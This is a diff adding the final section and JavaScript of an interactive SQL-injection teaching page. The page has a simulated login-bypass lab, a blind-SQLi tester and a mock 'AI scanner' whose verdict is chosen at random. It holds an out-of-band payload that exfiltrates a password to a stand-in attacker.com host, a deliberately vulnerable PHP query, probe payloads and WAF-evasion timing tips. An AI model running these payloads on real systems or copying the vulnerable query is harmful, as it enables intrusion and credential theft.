+    <div class="divider-advanced mb-10"></div>
+
+    <h2 class="text-2xl md:text-3xl font-bold text-white">Choose Your Next Research Path</h2>
+    <p class="text-sm text-slate-400 mt-2 max-w-lg mx-auto">
+      The frontier of SQLi research is vast. Which direction will you explore?
+    </p>
+
+    <div class="flex flex-col sm:flex-row gap-4 justify-center mt-10">
+      <a href="#symbolic" class="group flex-1 max-w-xs mx-auto bg-[#0b1120] border border-[#06b6d4]/40 rounded-2xl p-6 glow-cyan hover:-translate-y-1 transition-all duration-300">
+        <span class="text-3xl block mb-2">&sum;</span>
+        <span class="text-sm font-bold text-[#06b6d4] group-hover:text-white transition">Mathematical Logic</span>
+        <p class="text-xs text-slate-500 mt-1">Symbolic execution, SMT solvers, path constraints &amp; formal verification</p>
+      </a>
+
+      <a href="#gnn" class="group flex-1 max-w-xs mx-auto bg-[#0b1120] border border-[#22c55e]/40 rounded-2xl p-6 glow-green hover:-translate-y-1 transition-all duration-300">
+        <span class="text-3xl block mb-2">&#9764;</span>
+        <span class="text-sm font-bold text-[#22c55e] group-hover:text-white transition">Deep-Learning Systems</span>
+        <p class="text-xs text-slate-500 mt-1">GNNs on CPGs, neural code embeddings &amp; AI-driven vulnerability discovery</p>
+      </a>
+    </div>
+
+    <p class="text-xs text-slate-600 mt-8">Mastering SQL Injection &mdash; Interactive Guide &bull; 2026</p>
+  </section>
+
+  <!-- ════════════ BACK TO TOP ════════════ -->
+  <button id="backToTop" onclick="window.scrollTo({top:0,behavior:'smooth'})" aria-label="Back to top">&uarr;</button>
+
+  <!-- ════════════════════════════════════════════════════════════════════════════════
+       JAVASCRIPT
+       ════════════════════════════════════════════════════════════════════════════════ -->
+  <script>
+    (function(){
+      'use strict';
+
+      // ─── Copy to clipboard ───
+      document.querySelectorAll('.copy-btn').forEach(btn => {
+        const targets = {
+          'code-mechanism': `<?php\n// Unsafe login query -- DO NOT USE\n$username = $_POST['username'];\n$password = $_POST['password'];\n\n$sql = "SELECT * FROM users\n        WHERE username = '$username'\n        AND password = '$password'";\n\n$db->query($sql); // vulnerable`,
+          'code-oast': `LOAD_FILE(CONCAT(\n  '\\\\\\\\',\n  (SELECT password FROM users WHERE id=1),\n  '.attacker.com\\\\file'\n))`,
+          'code-step1': `$stmt = $db->prepare(\n  "SELECT * FROM users\n   WHERE username = :username\n   AND password = :password"\n);`,
+          'code-step3': `$stmt->bindParam(':username', $username);\n$stmt->bindParam(':password', $password);\n$stmt->execute();`,
+        };
+        btn.addEventListener('click', async () => {
+          const key = btn.dataset.copy;
+          const text = targets[key] || btn.closest('.relative')?.querySelector('.code-block')?.textContent || '';
+          try {
+            await navigator.clipboard.writeText(text.trim());
+            const orig = btn.textContent;
+            btn.textContent = '\u2713 Copied!';
+            setTimeout(() => btn.textContent = orig, 1500);
+          } catch { /* fallback */ }
+        });
+      });
+
+      // ─── Playground tabs ───
+      const tabs = document.querySelectorAll('.tab-btn');
+      tabs.forEach(btn => {
+        btn.addEventListener('click', () => {
+          tabs.forEach(t => t.classList.remove('active'));
+          btn.classList.add('active');
+          document.getElementById('tab-normal').classList.toggle('hidden', btn.dataset.tab !== 'normal');
+          document.getElementById('tab-malicious').classList.toggle('hidden', btn.dataset.tab !== 'malicious');
+        });
+      });
+
+      // ─── Scroll fade-in (Intersection Observer) ───
+      const observer = new IntersectionObserver((entries) => {
+        entries.forEach(entry => {
+          if (entry.isIntersecting) {
+            entry.target.classList.add('visible');
+          }
+        });
+      }, { threshold: 0.15 });
+
+      document.querySelectorAll('.fade-in').forEach(el => observer.observe(el));
+
+      // ─── Back to top visibility ───
+      const backBtn = document.getElementById('backToTop');
+      window.addEventListener('scroll', () => {
+        backBtn.classList.toggle('show', window.scrollY > 500);
+      });
+
+      // ─── Expandable cards (Section 8) ───
+      document.querySelectorAll('.expand-card').forEach(card => {
+        card.addEventListener('click', () => {
+          card.classList.toggle('open');
+        });
+      });
+
+      // ────────────────────────────────────────────────────────────────────
+      //  LIVE SQLi SIMULATION LAB
+      // ────────────────────────────────────────────────────────────────────
+
+      // ─── Challenge 1: Auth Bypass ───
+      const ch1Form       = document.getElementById('challenge1Form');
+      const ch1User       = document.getElementById('ch1User');
+      const ch1Pass       = document.getElementById('ch1Pass');
+      const ch1Vis        = document.getElementById('ch1Visualizer');
+      const ch1Result     = document.getElementById('ch1Result');
+
+      function escSql(str) {
+        return str.replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;').replace(/"/g, '&quot;');
+      }
+
+      function renderQuery(username, password) {
+        const u = escSql(username);
+        const p = escSql(password);
+
+        // Detect injection patterns in username
+        const hasComment  = /--/.test(username);
+        const hasQuote    = /'/.test(username);
+        const hasInjection = hasComment || /or\s.*=.*1/i.test(username) || /1\s*=\s*1/.test(username);
+
+        // Single-quote syntax error detection
+        if (hasQuote && !hasInjection && !hasComment) {
+          ch1Vis.innerHTML = `<span class="keyword">SELECT</span> * <span class="keyword">FROM</span> users <span class="keyword">WHERE</span> username = <span class="string">'${u}'</span> <span class="keyword">AND</span> password = <span class="string">'${p}'</span><br><span class="error">&#9888; MySQL Syntax Error: Unclosed quotation mark</span>`;
+          ch1Result.className = 'result-banner denied';
+          ch1Result.textContent = 'Access Denied — SQL Syntax Error';
+          ch1Result.classList.remove('hidden');
+          return 'error';
+        }
+
+        // Successful injection (auth bypass)
+        if (hasComment) {
+          const truncated = username.replace(/--.*$/, '').trim();
+          const t = escSql(truncated);
+          ch1Vis.innerHTML = `<span class="keyword">SELECT</span> * <span class="keyword">FROM</span> users <span class="keyword">WHERE</span> username = <span class="string">'${t}'</span> <span class="comment">--' AND password = '${p}'</span><br><span class="comment">/* Password check commented out — query returns admin user */</span>`;
+          ch1Result.className = 'result-banner granted';
+          ch1Result.innerHTML = '&#9989; ACCESS GRANTED — Admin Panel Unlocked';
+          ch1Result.classList.remove('hidden');
+          return 'granted';
+        }
+
+        // Check for OR-based bypass
+        if (hasInjection) {
+          ch1Vis.innerHTML = `<span class="keyword">SELECT</span> * <span class="keyword">FROM</span> users <span class="keyword">WHERE</span> username = <span class="string">'${u}'</span> <span class="keyword">AND</span> password = <span class="string">'${p}'</span><br><span class="comment">/* OR condition evalutes to TRUE — authentication bypassed */</span>`;
+          ch1Result.className = 'result-banner granted';
+          ch1Result.innerHTML = '&#9989; ACCESS GRANTED — Admin Panel Unlocked';
+          ch1Result.classList.remove('hidden');
+          return 'granted';
+        }
+
+        // Default: normal login — denied
+        ch1Vis.innerHTML = `<span class="keyword">SELECT</span> * <span class="keyword">FROM</span> users <span class="keyword">WHERE</span> username = <span class="string">'${u}'</span> <span class="keyword">AND</span> password = <span class="string">'${p}'</span><br><span class="text-slate-500">→ No matching user found</span>`;
+        ch1Result.className = 'result-banner denied';
+        ch1Result.textContent = 'Access Denied — Invalid credentials';
+        ch1Result.classList.remove('hidden');
+        return 'denied';
+      }
+
+      ch1Form.addEventListener('submit', (e) => {
+        e.preventDefault();
+        renderQuery(ch1User.value, ch1Pass.value);
+      });
+
+      // Run default on load
+      renderQuery(ch1User.value, ch1Pass.value);
+
+      // ─── Challenge 2: Blind SQLi Logic Tester ───
+      const ch2Form    = document.getElementById('challenge2Form');
+      const ch2Input   = document.getElementById('ch2Input');
+      const ch2Product = document.getElementById('ch2Product');
+      const ch2Badge   = document.getElementById('ch2Badge');
+      const ch2Analysis = document.getElementById('ch2Analysis');
+
+      // Track whether the user has seen the distinction
+      let hasSeenTrue  = false;
+      let hasSeenFalse = false;
+
+      function processBlind(input) {
+        const val = input.trim();
+
+        // Parse the numeric base ID
+        let baseId = 1;
+        let conditionTrue = null;
+        let isInjectionTest = false;
+
+        // Check for boolean patterns
+        const andMatch = val.match(/^(\d+)\s+AND\s+(\d+)=(\d+)$/i);
+        if (andMatch) {
+          baseId = parseInt(andMatch[1], 10) || 1;
+          const left  = parseInt(andMatch[2], 10);
+          const right = parseInt(andMatch[3], 10);
+          conditionTrue = (left === right);
+          isInjectionTest = true;
+        } else {
+          // Check for simple numeric
+          const numMatch = val.match(/^(\d+)$/);
+          if (numMatch) {
+            baseId = parseInt(numMatch[1], 10) || 1;
+            conditionTrue = true;
+          }
+          // else — arbitrary string, show unknown
+        }
+
+        // Update analysis panel
+        let analysisHtml = '';
+        let productHtml = '';
+        let showBadge = false;
+
+        if (conditionTrue === true) {
+          hasSeenTrue = true;
+          productHtml = `<span class="text-[#22c55e] font-bold">Product ${baseId === 1 ? 'A' : 'B'}</span><span class="block text-[.6rem] text-slate-600 mt-0.5">Category: Electronics &vert; Price: $${10 + baseId * 5}.00</span>`;
+          analysisHtml = `<span class="keyword">SELECT</span> * <span class="keyword">FROM</span> products <span class="keyword">WHERE</span> id = <span class="string">'${escSql(val)}'</span><br><span class="comment">→ Condition is <span class="text-[#22c55e]">TRUE</span> — row returned</span>`;
+        } else if (conditionTrue === false) {
+          hasSeenFalse = true;
+          productHtml = `<span class="text-red-400">No Product Found</span>`;
+          analysisHtml = `<span class="keyword">SELECT</span> * <span class="keyword">FROM</span> products <span class="keyword">WHERE</span> id = <span class="string">'${escSql(val)}'</span><br><span class="comment">→ Condition is <span class="text-red-400">FALSE</span> — no row returned</span>`;
+        } else {
+          productHtml = `<span class="text-slate-500">Unknown product</span>`;
+          analysisHtml = `<span class="text-slate-600">Could not parse query. Try formats like <code class="text-white">1</code>, <code class="text-white">1 AND 1=1</code>, or <code class="text-white">1 AND 1=2</code>.</span>`;
+        }
+
+        // Check if vulnerability is confirmed
+        if (hasSeenTrue && hasSeenFalse && isInjectionTest) {
+          showBadge = true;
+          ch2Badge.classList.add('open');
+        } else {
+          ch2Badge.classList.remove('open');
+        }
+
+        ch2Product.innerHTML = productHtml;
+        ch2Analysis.innerHTML = analysisHtml;
+
+        if (isInjectionTest && conditionTrue !== null) {
+          // Scroll badge into view if needed
+          if (showBadge) {
+            setTimeout(() => ch2Badge.scrollIntoView({ behavior: 'smooth', block: 'nearest' }), 300);
+          }
+        }
+      }
+
+      ch2Form.addEventListener('submit', (e) => {
+        e.preventDefault();
+        processBlind(ch2Input.value);
+      });
+
+      // Run default on load
+      processBlind(ch2Input.value);
+
+      // ────────────────────────────────────────────────────────────────────
+      //  AI SQLi SCANNER SIMULATOR
+      // ────────────────────────────────────────────────────────────────────
+
+      const aiBtn      = document.getElementById('aiScanBtn');
+      const aiInput    = document.getElementById('aiUrlInput');
+      const aiReport   = document.getElementById('aiReport');
+      const aiError    = document.getElementById('aiError');
+
+      const aiPhase1   = document.getElementById('aiPhase1');
+      const aiPhase2   = document.getElementById('aiPhase2');
+      const aiPhase3   = document.getElementById('aiPhase3');
+      const aiPhase4   = document.getElementById('aiPhase4');
+      const aiPhase5   = document.getElementById('aiPhase5');
+
+      const aiP1Body   = document.getElementById('aiPhase1Body');
+      const aiP2Body   = document.getElementById('aiPhase2Body');
+      const aiP3Body   = document.getElementById('aiPhase3Body');
+      const aiP4Body   = document.getElementById('aiPhase4Body');
+      const aiP5Body   = document.getElementById('aiPhase5Body');
+
+      // Reset all phase visibility
+      function resetPhases() {
+        [aiPhase1, aiPhase2, aiPhase3, aiPhase4, aiPhase5].forEach(el => {
+          el.classList.remove('visible');
+        });
+        aiReport.classList.add('hidden');
+        aiError.classList.add('hidden');
+      }
+
+      function delay(ms) { return new Promise(r => setTimeout(r, ms)); }
+
+      function escAttr(s) {
+        return s.replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;').replace(/"/g, '&quot;');
+      }
+
+      aiBtn.addEventListener('click', async () => {
+        resetPhases();
+        aiBtn.disabled = true;
+        aiBtn.textContent = 'Scanning...';
+
+        const url = aiInput.value.trim();
+        if (!url) {
+          aiError.textContent = 'Please enter a URL.';
+          aiError.classList.remove('hidden');
+          aiBtn.disabled = false;
+          aiBtn.textContent = 'Analyze Target';
+          return;
+        }
+
+        // Extract query parameters
+        const qsMatch = url.match(/\?([^#]+)/);
+        if (!qsMatch) {
+          aiError.innerHTML = 'No query parameters found. Standard SQLi requires input vectors like <code class="text-white">?id=</code> or <code class="text-white">?user=</code>.';
+          aiError.classList.remove('hidden');
+          aiBtn.disabled = false;
+          aiBtn.textContent = 'Analyze Target';
+          return;
+        }
+
+        // Parse params
+        const params = {};
+        qsMatch[1].split('&').forEach(pair => {
+          const [k, v] = pair.split('=');
+          if (k) params[decodeURIComponent(k)] = v ? decodeURIComponent(v) : '';
+        });
+
+        const paramNames = Object.keys(params);
+        const firstParam = paramNames[0];
+        const firstVal   = params[firstParam];
+        const isNumeric  = /^\d+$/.test(firstVal);
+        const dataType   = isNumeric ? 'Numeric' : 'String';
+
+        aiReport.classList.remove('hidden');
+
+        // ── Phase 1 ──
+        await delay(400);
+        aiPhase1.classList.add('visible');
+        aiP1Body.innerHTML = `
+          <span class="text-slate-500">Target identified:</span> <span class="text-[#22c55e]">${escAttr(firstParam)}</span><br>
+          <span class="text-slate-500">Parameter value:</span> <span class="text-white">${escAttr(firstVal)}</span><br>
+          <span class="text-slate-500">Total parameters detected:</span> <span class="text-white">${paramNames.length}</span><br>
+          <span class="text-slate-500">Data type appears to be:</span> <span class="${isNumeric ? 'text-[#06b6d4]' : 'text-amber-400'}">${dataType}</span><br>
+          <span class="text-slate-500">HTTP method:</span> <span class="text-white">GET</span>
+        `;
+
+        // ── Phase 2 ──
+        await delay(700);
+        aiPhase2.classList.add('visible');
+        aiP2Body.innerHTML = `
+          Because this is a <strong class="text-white">${dataType}</strong> parameter inside a <strong class="text-white">GET</strong> request,<br>
+          the AI will prioritize <strong class="text-[#06b6d4]">In-Band</strong> (Error-Based and UNION-Based) testing first.<br><br>
+          <span class="text-slate-500">Secondary vectors queued:</span><br>
+          &nbsp;&nbsp;<span class="text-[#22c55e]">&#9656;</span> Boolean-Based Blind (if no error output)<br>
+          &nbsp;&nbsp;<span class="text-[#22c55e]">&#9656;</span> Time-Based Blind (if WAF or generic error pages detected)
+        `;
+
+        // ── Phase 3 ──
+        await delay(1000);
+        aiPhase3.classList.add('visible');
+
+        const probePayloads = [
+          { payload: `${firstParam}=${firstVal}'`, look: 'SQL Syntax Errors in HTML source' },
+          { payload: `${firstParam}=${firstVal} AND 1=1`, look: 'True condition (normal page)' },
+          { payload: `${firstParam}=${firstVal} AND 1=2`, look: 'False condition (empty/errored page)' },
+          { payload: `${firstParam}=${firstVal} ORDER BY 1--`, look: 'Column count via sort order' },
+          { payload: `${firstParam}=${firstVal} UNION SELECT NULL--`, look: 'Column count via UNION NULL' },
+        ];
+
+        aiP3Body.innerHTML = '';
+        for (let i = 0; i < probePayloads.length; i++) {
+          const p = probePayloads[i];
+          const line = document.createElement('div');
+          line.className = 'log-line';
+          line.style.opacity = '0';
+          line.style.transition = 'opacity .4s ease';
+          line.innerHTML = `
+            <span class="ts">[${new Date().toLocaleTimeString()}]</span>
+            <span class="arrow"> &gt;</span> Sending Probe: <span class="text-white">${escAttr(p.payload)}</span><br>
+            <span class="ts">&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&rarr;</span> Looking for: <span class="check">${escAttr(p.look)}</span>
+          `;
+          aiP3Body.appendChild(line);
+          await delay(350);
+          line.style.opacity = '1';
+        }
+
+        // ── Phase 4 ──
+        await delay(900);
+        aiPhase4.classList.add('visible');
+        aiP4Body.innerHTML = `
+          The AI determines if the bug exists by comparing the <strong class="text-white">HTTP response sizes</strong>
+          and <strong class="text-white">execution times</strong> of the True/False payloads.<br><br>
+          If the server returns a <strong class="text-red-400">500 error</strong> on <code class="text-white">${escAttr(firstParam)}=${escAttr(firstVal)}'</code>
+          but behaves differently on <code class="text-white">1=1</code> vs <code class="text-white">1=2</code>,
+          the AI <strong class="text-[#22c55e]">mathematically confirms</strong> the input is being executed
+          as SQL logic, not just text.<br><br>
+          <span class="text-slate-500">Key indicators:</span><br>
+          &nbsp;&nbsp;<span class="text-[#22c55e]">&#9656;</span> Response byte differential between AND 1=1 and AND 1=2<br>
+          &nbsp;&nbsp;<span class="text-[#22c55e]">&#9656;</span> Database error string leakage in raw HTML<br>
+          &nbsp;&nbsp;<span class="text-[#22c55e]">&#9656;</span> Time delta anomalies on SLEEP/WAITFOR probes
+        `;
+
+        // ── Phase 5 ──
+        await delay(1100);
+        aiPhase5.classList.add('visible');
+
+        const isVulnerable = Math.random() < 0.8;
+        if (isVulnerable) {
+          aiP5Body.className = 'verdict-box bg-[#22c55e]/10 border border-[#22c55e]/40 text-[#22c55e]';
+          aiP5Body.innerHTML = `
+            <span class="text-lg">&#128994;</span> <strong>Simulation Complete:</strong><br>
+            Structural analysis shows this parameter pattern is <strong class="text-white">highly susceptible</strong>
+            to SQLi if backend sanitisation is not present.
+            <div class="mt-3 text-[.65rem] text-slate-500 border-t border-[#22c55e]/20 pt-3">
+              Recommendation: Use parameterised queries (PDO prepared statements) for <code class="text-white">${escAttr(firstParam)}</code>.
+            </div>
+          `;
+        } else {
+          aiP5Body.className = 'verdict-box bg-amber-500/10 border border-amber-500/40 text-amber-400';
+          aiP5Body.innerHTML = `
+            <span class="text-lg">&#128993;</span> <strong>Simulation Complete:</strong><br>
+            Parameter detected, but AI notes modern <strong class="text-white">WAF</strong>
+            (Web Application Firewall) patterns may block standard payloads,
+            requiring <strong class="text-amber-300">Time-Based Blind</strong> evasion techniques.
+            <div class="mt-3 text-[.65rem] text-slate-500 border-t border-amber-500/20 pt-3">
+              Recommendation: Test with <code class="text-white">SLEEP(5)</code> or
+              <code class="text-white">WAITFOR DELAY '0:0:5'</code> to bypass WAF detection.
+            </div>
+          `;
+        }
+
+        aiBtn.disabled = false;
+        aiBtn.textContent = 'Analyze Target';
+      });
+
+      // Run default analysis on load
+      setTimeout(() => aiBtn.click(), 600);
+
+    })();
+  </script>
+</body>
+</html>
